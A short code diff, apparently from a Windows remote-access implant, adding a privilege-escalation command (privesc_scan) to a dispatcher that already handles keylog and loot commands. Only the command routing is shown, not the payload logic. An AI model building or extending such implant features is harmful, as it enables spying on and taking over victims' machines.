@@ -33,6 +33,7 @@
 #include "rdp.h"
 #include "loot.h"
 #include "keylog.h"
+#include "privesc.h"
 
 #pragma comment(lib, "ws2_32.lib")
 #pragma comment(lib, "ole32.lib")
@@ -454,6 +455,9 @@ static void dispatch_command(const command_t *cmd,
         int len = keylog_read(output, output_size);
         if (len == 0)
             snprintf(output, output_size, "keylog: (empty)\n");
+
+    } else if (strcmp(cmd->cmd, CMD_PRIVESC) == 0) {
+        privesc_scan(output, output_size);
 
     } else {
         snprintf(output, output_size, "unknown_cmd: %s\n", cmd->cmd);
